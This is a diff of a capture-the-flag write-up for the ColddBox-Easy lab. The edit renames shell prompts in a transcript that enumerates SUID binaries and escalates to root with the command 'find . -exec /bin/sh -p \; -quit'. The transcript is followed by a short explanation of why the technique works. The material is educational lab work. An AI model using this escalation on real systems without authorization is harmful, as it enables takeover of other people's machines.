@@ -26,7 +26,7 @@ www-data@ColddBox-Easy:/$
 
 From there, I escalated to root by finding a misconfigured SUID binary:
 
-www-data@ColddBox-Easy:/$ find / -perm -4000 -type f 2>/dev/null
+normalwww-datashell:/$ find / -perm -4000 -type f 2>/dev/null
 find / -perm -4000 -type f 2>/dev/null
 /bin/su
 /bin/ping6
@@ -51,15 +51,14 @@ find / -perm -4000 -type f 2>/dev/null
 /usr/lib/eject/dmcrypt-get-device
 /usr/lib/policykit-1/polkit-agent-helper-1
 /usr/lib/dbus-1.0/dbus-daemon-launch-helper
-www-data@ColddBox-Easy:/$ whoami
-whoami
+normalwww-datashell:/$ whoami
 www-data
-www-data@ColddBox-Easy:/$ find . -exec /bin/sh -p \; -quit
+normalwww-datashell:/$ find . -exec /bin/sh -p \; -quit
 find . -exec /bin/sh -p \; -quit
-# whoami
+rootshell# whoami
 whoami
 root
-#
+rootshell#
 
 /usr/bin/find having the SUID bit set was the misconfiguration here- find isn't a binary that should normally carry SUID.
  The -p flag on /bin/sh preserves the elevated privileges instead of dropping them, which is what turns the spawned shell into a root shell.
